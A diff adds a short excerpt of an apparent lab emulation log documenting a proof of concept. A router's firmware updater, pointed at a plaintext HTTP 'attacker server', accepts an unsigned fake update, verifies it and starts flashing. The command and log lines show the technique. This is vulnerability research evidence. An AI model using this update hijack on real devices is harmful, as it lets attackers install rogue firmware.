@@ -1,0 +1,43 @@
+B08-03 run4-ota - excerpt of emulation_evidence/poc_ota_transcript.txt (L<n> = line number there);
+separate boot of the same lab image as poc_gate_transcript.txt (vendor userland up, /etc/version 1.1.10.208526);
+download-progress and wait lines omitted here, the complete log is the transcript file.
+
+L8    --- [5] OTA path: vendor fwupd -m 2 -u http://127.0.0.1:8090 (attacker server, plaintext HTTP) ---
+L11   $ fwupd -m 2 -u http://127.0.0.1:8090 -d
+L15   > GET /api/v2/fw/update?mac_address=&model_number=&hardware_version=1&installed_version=1.1.10.208526&serial_number= HTTP/1.1
+L20   < HTTP/1.1 200 OK
+L29   [fwupd] currVersion: 1.1.10.208526
+L35   [fwupd] ServerURI: http://127.0.0.1:8090
+L53   [fwupd] FwUpdChecker_v2::success
+L55   [fwupd] version:9.9.99.999999
+L57   [fwupd] download_url:http://127.0.0.1:8090/FW_MX5300_9.9.99.999999_prod.img
+L58   [fwupd] checksum:EEE463D2
+L59   [fwupd] signed:false
+L65   [fwupd] version: 9.9.99.999999
+L67   [fwupd] download_url: http://127.0.0.1:8090/FW_MX5300_9.9.99.999999_prod.img
+L68   [fwupd] checksum: EEE463D2
+L69   [fwupd] signed: false
+L74   [fwupd] filename: FW_MX5300_9.9.99.999999_prod.img
+L80   [fwupd] download location = /tmp/var/config/downloads
+L81   [fwupd] filename:_1.img, version:9.9.99.999999, license:N, set_download:Y
+L83   [fwupd] uri_ : http://127.0.0.1:8090/FW_MX5300_9.9.99.999999_prod.img
+L85   [fwupd] checksum_ : EEE463D2
+L88   [fwupd] fullpath: /tmp/var/config/downloads/_1.img
+L94   [fwupd] Downloading..
+L98   [fwupd] set_stateprogress: state 3, progress 1
+L102  59637504 bytes (56.9MB) copied, 29.769403 seconds, 1.9MB/s
+L103  Cannot access MTD device /dev/mtd18: No such file or directory
+L104  Error: environment not initialized
+L114  [fwupd] 59637760 / 59637760
+L115  [fwupd] set_stateprogress: state 3, progress 100
+L116  [fwupd] FWJob::completionCallback for Firmware
+L117  [fwupd] Image verification succeeded (1)
+L118  [fwupd] name=_1.img, ext=, partition=/dev/mmcblk0p16, version=9.9.99.999999
+L120  [fwupd] Flashing..
+L121  [fwupd] Image: /tmp/var/config/downloads/_1.img
+L128  [fwupd] QuitHandler: sig = 15
+L131  [fwupd exit=0]
+L133  console: [fw.sh] verify_linksys_header: success
+L135  122s GET /api/v2/fw/update?mac_address=&model_number=&hardware_version=1&installed_version=1.1.10.208526&serial_number= HTTP/1.1
+L139  125s GET /FW_MX5300_9.9.99.999999_prod.img HTTP/1.1
+L143  === LAB POC END ===
